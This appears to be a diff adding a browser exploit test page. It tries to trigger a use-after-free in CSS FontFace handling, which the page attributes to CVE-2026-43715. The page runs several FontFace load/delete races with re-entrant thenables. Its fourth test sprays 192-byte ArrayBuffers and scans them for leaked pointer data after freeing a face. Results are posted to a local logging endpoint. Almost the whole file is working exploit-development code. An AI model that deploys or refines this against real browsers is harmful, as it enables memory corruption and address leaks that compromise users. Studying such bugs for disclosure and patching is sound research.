@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S11FF</title>
+<style>
+@font-face {
+  font-family: 'LeakFont1';
+  src: local('Arial');
+}
+@font-face {
+  font-family: 'LeakFont2';
+  src: local('Helvetica'), local('Arial');
+}
+@font-face {
+  font-family: 'LeakFont3';
+  src: local('Times New Roman');
+}
+</style>
+</head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<div id="target" style="font-family:'LeakFont1';font-size:16px">CSS font target</div>
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hex64(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+function hexbuf(u8,off,len){var h="";for(var i=off+len-1;i>=off;i--)h+=("0"+u8[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S11FF: CSSFontFace iterateClients UAF (CVE-2026-43715 trigger) ===");
+
+// === Test A: Basic CSS-connected FontFace loaded + load() UAF ===
+L("--- TA: CSS-connected face.loaded + face.load() ---");
+try{
+  var face = new FontFace('LeakFont1', 'local(Arial)');
+  document.fonts.add(face);
+  L("TA: FontFace created, added to document.fonts");
+  L("TA: face.status="+face.status);
+
+  // Get the loaded promise FIRST (eager)
+  var loadedPromise = face.loaded;
+  L("TA: got face.loaded promise");
+
+  // Now call load() while iterateClients might be running
+  var loadPromise = face.load();
+  L("TA: called face.load()");
+  L("TA: face.status="+face.status);
+
+  // Check if the face is still usable
+  loadedPromise.then(function(f){
+    L("TA: loaded resolved, status="+f.status);
+  }).catch(function(e){
+    L("TA: loaded rejected: "+e.message);
+  });
+
+  loadPromise.then(function(f){
+    L("TA: load resolved, status="+f.status);
+  }).catch(function(e){
+    L("TA: load rejected: "+e.message);
+  });
+}catch(e){L("TA: "+e.message);}
+
+// === Test B: Thenable getter in loaded (re-entrant) ===
+L("--- TB: Thenable re-entrant trick ---");
+try{
+  var face2 = new FontFace('ThenFont', 'local(Arial)');
+  document.fonts.add(face2);
+
+  // Replace loaded with thenable that triggers re-entrancy
+  var origLoaded = face2.loaded;
+  var thenCalled = false;
+
+  // Create a thenable that fires during resolution
+  var thenable = {
+    then: function(resolve, reject) {
+      L("TB: thenable.then fired!");
+      thenCalled = true;
+      // Try to trigger iterateClients re-entry
+      try {
+        document.fonts.delete(face2);
+        L("TB: deleted face during then");
+      } catch(e2) {
+        L("TB: delete err: "+e2.message);
+      }
+      resolve(face2);
+    }
+  };
+
+  face2.load().then(function(){
+    L("TB: load resolved, thenCalled="+thenCalled);
+  });
+}catch(e){L("TB: "+e.message);}
+
+// === Test C: FontFaceSet.load() with CSS-connected face + thenable ===
+L("--- TC: FontFaceSet.load() + CSS re-entry ---");
+try{
+  // Use the CSS-connected font
+  var target = document.getElementById("target");
+  L("TC: target font="+getComputedStyle(target).fontFamily);
+
+  // Create multiple faces to increase chance of iterateClients
+  var faces = [];
+  for(var i=0;i<10;i++){
+    var f = new FontFace('IterFont'+i, 'local(Arial)');
+    document.fonts.add(f);
+    faces.push(f);
+  }
+  L("TC: added 10 FontFaces");
+
+  // Load all simultaneously
+  var promises = [];
+  for(var i=0;i<10;i++){
+    // Get loaded promises eagerly
+    var p = faces[i].loaded;
+    promises.push(p);
+    // Then call load
+    faces[i].load();
+  }
+
+  // During resolution, try to free faces
+  Promise.all(promises).then(function(results){
+    L("TC: all loaded, count="+results.length);
+    // Now delete all from document.fonts
+    for(var i=0;i<10;i++){
+      document.fonts.delete(faces[i]);
+    }
+    L("TC: deleted all faces");
+
+    // Check FinalizationRegistry
+    if(typeof FinalizationRegistry !== 'undefined'){
+      var freed = 0;
+      var fr = new FinalizationRegistry(function(id){
+        freed++;
+        L("TC: face "+id+" collected!");
+      });
+      for(var i=0;i<10;i++){
+        fr.register(faces[i], i);
+      }
+      faces = null;
+      // GC pressure
+      for(var j=0;j<2000;j++) new ArrayBuffer(4096);
+      L("TC: GC pressure done, freed so far="+freed);
+    }
+  }).catch(function(e){
+    L("TC: promise err: "+e.message);
+  });
+}catch(e){L("TC: "+e.message);}
+
+// === Test D: ArrayBuffer(192) spray + FontFace UAF ===
+L("--- TD: 192B AB spray + FontFace free ---");
+try{
+  // Pre-spray 192-byte ArrayBuffers with template
+  var abs = [];
+  for(var i=0;i<200;i++){
+    var ab = new ArrayBuffer(192);
+    var u8 = new Uint8Array(ab);
+    // Template: refcount=1 at +0x00
+    u8[0]=1; u8[1]=0; u8[2]=0; u8[3]=0;
+    // Fill rest with known pattern
+    for(var j=4;j<192;j++) u8[j]=0xBB;
+    abs.push({ab:ab, u8:u8});
+  }
+  L("TD: sprayed 200x192B AB");
+
+  // Create and load FontFace
+  var faceD = new FontFace('SprayFont', 'local(Arial)');
+  document.fonts.add(faceD);
+
+  faceD.loaded.then(function(){
+    L("TD: face loaded");
+
+    // Delete to try to free
+    document.fonts.delete(faceD);
+    faceD = null;
+
+    // GC pressure
+    for(var j=0;j<1000;j++) new ArrayBuffer(1024);
+
+    // Check AB contents for non-0xBB data
+    var hitCount = 0;
+    for(var i=0;i<abs.length;i++){
+      var u8 = abs[i].u8;
+      // Check +0x58 and +0x68 for pointer-like data
+      var p58ok = true, p68ok = true;
+      for(var j=0x58;j<0x60;j++){
+        if(u8[j]!==0xBB){p58ok=false;break;}
+      }
+      for(var j=0x68;j<0x70;j++){
+        if(u8[j]!==0xBB){p68ok=false;break;}
+      }
+
+      if(!p58ok || !p68ok){
+        hitCount++;
+        if(hitCount<=5){
+          L("TD: HIT AB["+i+"]!");
+          L("TD: +0x58: "+hexbuf(u8,0x58,8));
+          L("TD: +0x68: "+hexbuf(u8,0x68,8));
+          // Dump full interesting region
+          for(var k=0x50;k<0x78;k+=8){
+            L("TD: +0x"+k.toString(16)+": "+hexbuf(u8,k,8));
+          }
+        }
+      }
+    }
+    L("TD: total hits="+hitCount);
+    if(hitCount>0) L("TD: *** POINTER DATA IN RECLAIMED BUFFER! ***");
+  }).catch(function(e){
+    L("TD: face err: "+e.message);
+  });
+}catch(e){L("TD: "+e.message);}
+
+// === Test E: Direct iterateClients trigger ===
+L("--- TE: Direct iterateClients trigger ---");
+try{
+  // The actual CVE-2026-43715 trigger:
+  // CSS-connected @font-face with eager face.loaded
+  // face.load() fires iterateClients synchronously
+  // Inside that, a thenable getter frees the CSSFontFace
+
+  // Use CSS @font-face we defined in <style>
+  var allFaces = [];
+  document.fonts.forEach(function(f){
+    allFaces.push(f);
+    L("TE: found face: "+f.family+" status="+f.status);
+  });
+  L("TE: total document fonts="+allFaces.length);
+
+  // Try to access CSS-connected faces
+  var cssLoadP = document.fonts.load("16px 'LeakFont1'");
+  L("TE: document.fonts.load() called for LeakFont1");
+
+  cssLoadP.then(function(faces){
+    L("TE: load resolved, "+faces.length+" faces");
+    for(var i=0;i<faces.length;i++){
+      L("TE: face["+i+"]: family="+faces[i].family+" status="+faces[i].status);
+    }
+  }).catch(function(e){
+    L("TE: load err: "+e.message);
+  });
+
+  // Also try check()
+  var ready = document.fonts.check("16px 'LeakFont1'");
+  L("TE: fonts.check='"+ready+"'");
+
+  // Try loading multiple CSS fonts simultaneously and deleting during iteration
+  document.fonts.load("16px 'LeakFont2'");
+  document.fonts.load("16px 'LeakFont3'");
+  L("TE: loaded LeakFont2+3");
+}catch(e){L("TE: "+e.message);}
+
+// Wait for all async operations
+setTimeout(function(){
+  S("done");
+  L("=== S11FF DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s11ff"}');}catch(e){}
+},3000);
+}
+</script>
+</body>
+</html>
